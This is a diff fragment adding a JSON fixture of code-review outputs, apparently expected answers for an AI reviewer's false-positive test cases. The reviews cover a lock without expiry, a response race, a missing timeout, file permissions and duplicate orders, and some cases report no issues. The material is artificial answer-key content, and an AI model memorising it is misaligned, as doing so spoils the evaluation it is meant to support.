+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/scheduler/leader.ts\n      issue_header: |\n        Lock Without Expiry\n      issue_content: |\n        The leader key is set with `NX` but no TTL. If the leading instance crashes, is OOM-killed or loses its connection between `claimLeadership` and `releaseLeadership`, the `finally` block never runs and `leader:digest` stays in Redis forever. Every instance then gets `not-leader` on every tick, so digests stop being sent until someone deletes the key by hand. The scheduler logs this only as a normal 'digest tick' with result `not-leader`, so nothing flags it. Set an expiry longer than the longest expected run, for example with `'PX', ttlMs`.\n      start_line: 11\n      end_line: 11\n      existing_code: |\n        const reply = await redis.set(`leader:${name}`, instanceId, 'NX')\n      improved_code: |\n        const reply = await redis.set(`leader:${name}`, instanceId, 'PX', LEADER_TTL_MS, 'NX')\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-vue-search-filters": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/views/SearchView.vue\n      issue_header: |\n        Stale Response Race\n      issue_content: |\n        `runSearch` has no guard against out-of-order responses, unlike `FacetPanel`, which uses a `ticket`. If the user changes filters twice more than 250ms apart and the first request is slower, its response lands last. It overwrites `result` with hits for the old filters and sets `loading` to false while the newer request is still pending. The list then no longer matches the filters shown in the UI and the URL.\n      start_line: 23\n      end_line: 34\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-tracking-crm-sync": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        tracking/client.py\n      issue_header: |\n        Missing Timeout\n      issue_content: |\n        `post_status` calls `requests.post` with no `timeout`, while the same PR adds `TIMEOUT` for `get_status`. If the CRM gateway accepts the connection but never replies, the `push_status_to_crm` Celery task blocks forever and ties up a worker. `requests.Timeout` is also what the retry config in `refresh_shipment` relies on, so a hang here would never raise.\n      start_line: 29\n      end_line: 33\n      existing_code: |\n        response = requests.post(\n            f\"{settings.CRM_URL}/shipments/{quote(reference, safe='')}/status\",\n            json={\"status\": status},\n            headers={\"Authorization\": f\"Bearer {settings.CRM_TOKEN}\"},\n        )\n      improved_code: |\n        response = requests.post(\n            f\"{settings.CRM_URL}/shipments/{quote(reference, safe='')}/status\",\n            json={\"status\": status},\n            headers={\"Authorization\": f\"Bearer {settings.CRM_TOKEN}\"},\n            timeout=TIMEOUT,\n        )\n    - relevant_file: |\n        tracking/cache.py\n      issue_header: |\n        File Permissions\n      issue_content: |\n        `tempfile.mkstemp` creates the temp file with mode 0600, and `os.replace` moves it over the target. The snapshot therefore ends up readable only by the writing user, whatever the previous file's mode was. If another process or user (for example a separate reader service) reads `SNAPSHOT_PATH`, it fails with `PermissionError` after the first write by this task.\n      start_line: 10\n      end_line: 10\n      existing_code: |\n        descriptor, temp_name = tempfile.mkstemp(dir=path.parent, suffix=\".tmp\")\n      improved_code: |\n        descriptor, temp_name = tempfile.mkstemp(dir=path.parent, suffix=\".tmp\")\n        os.fchmod(descriptor, 0o644)\n    - relevant_file: |\n        tracking/tasks.py\n      issue_header: |\n        Possible Bug\n      issue_content: |\n        `push_status_to_crm` sends `shipment.status` without checking it. The `status` column is nullable (`all_statuses` filters `status IS NOT NULL`), so a shipment that was never refreshed is pushed to the CRM as `{\"status\": null}`. This can overwrite a valid CRM status with null.\n      start_line: 32\n      end_line: 32\n      existing_code: |\n        client.post_status(shipment.reference, shipment.status)\n      improved_code: |\n        if shipment.status is None:\n            log.warning(\"shipment %s has no status to push\", shipment_id)\n            return\n        client.post_status(shipment.reference, shipment.status)\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-rn-app-lock": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-webhook-dispatcher": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-rn-order-form": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/screens/OrderFormScreen.tsx\n      issue_header: |\n        Duplicate Orders\n      issue_content: |\n        The submit button is only disabled by `canSubmit`, which ignores `submitting`. While `createOrder` is in flight the button stays enabled, so a second tap on a slow connection calls `submit` again and places a duplicate order. `createOrder` is not idempotent here.\n      start_line: 45\n      end_line: 45\n      existing_code: |\n        const canSubmit = Object.keys(lines).length > 0 && !hasInvalid\n      improved_code: |\n        const canSubmit = Object.keys(lines).length > 0 && !hasInvalid && !submitting\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-sql-matview-refresh": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-py-backfill-migration": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-rate-limiter-middleware": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  }
+ }
+}
